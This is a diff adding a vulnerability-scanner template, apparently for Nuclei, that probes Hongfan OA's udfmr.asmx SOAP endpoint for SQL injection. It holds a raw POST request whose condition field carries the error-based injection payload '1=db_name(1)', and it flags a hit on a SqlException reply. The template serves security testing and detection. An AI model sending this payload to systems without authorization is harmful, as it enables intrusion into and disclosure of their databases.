@@ -1,0 +1,32 @@
+id: hongfan-ioffice-sqli
+info:
+  name: Hongfan OA udfmr.asmx - SQL injection
+  severity: high
+  tags:
+  - hongfan
+  - oa
+  - sqli
+  - vuln
+requests:
+- raw:
+  - "POST /iOffice/prg/set/wss/udfmr.asmx HTTP/1.1\nHost: {{Hostname}}\nContent-Type: text/xml; charset=utf-8\nSOAPAction:\
+    \ http://tempuri.org/ioffice/udfmr/GetEmpSearch\n\n<?xml version=\"1.0\" encoding=\"utf-8\"?>\n<soap:Envelope xmlns:xsi=\"\
+    http://www.w3.org/2001/XMLSchema-instance\" xmlns:xsd=\"http://www.w3.org/2001/XMLSchema\" xmlns:soap=\"http://schemas.xmlsoap.org/soap/envelope/\"\
+    >\n  <soap:Body>\n    <GetEmpSearch xmlns=\"http://tempuri.org/ioffice/udfmr\">\n      <condition>1=db_name(1)</condition>\n\
+    \    </GetEmpSearch>\n  </soap:Body>\n</soap:Envelope>\n"
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - 'System.Data.SqlClient.SqlException:'
+    - nvarchar
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/xml
+  - type: status
+    status:
+    - 500
